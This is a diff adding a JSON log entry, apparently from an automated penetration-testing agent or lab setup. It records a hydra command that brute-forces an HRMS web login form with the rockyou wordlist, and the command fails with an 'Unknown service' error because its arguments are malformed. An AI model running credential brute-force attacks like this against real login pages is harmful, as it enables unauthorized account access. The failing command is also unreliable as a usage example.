@@ -1,0 +1,14 @@
+{
+  "technique": "security_tool",
+  "target": "unknown",
+  "command": [
+    "hydra",
+    "-L",
+    "/usr/share/wordlists/rockyou.txt",
+    "-P",
+    "/usr/share/wordlists/rockyou.txt",
+    "http-form-post",
+    "http://hrms-web:8080/account/Login:username=^USER^&password=^PASS^:Invalid username or password"
+  ],
+  "result": "docker exec kali hydra -L /usr/share/wordlists/rockyou.txt -P /usr/share/wordlists/rockyou.txt http-form-post http://hrms-web:8080/account/Login:username=^USER^&password=^PASS^:Invalid username or password exited 255: [ERROR] Unknown service: http://hrms-web:8080/account/Login:username=^USER^&password=^PASS^:Invalid username or password"
+}
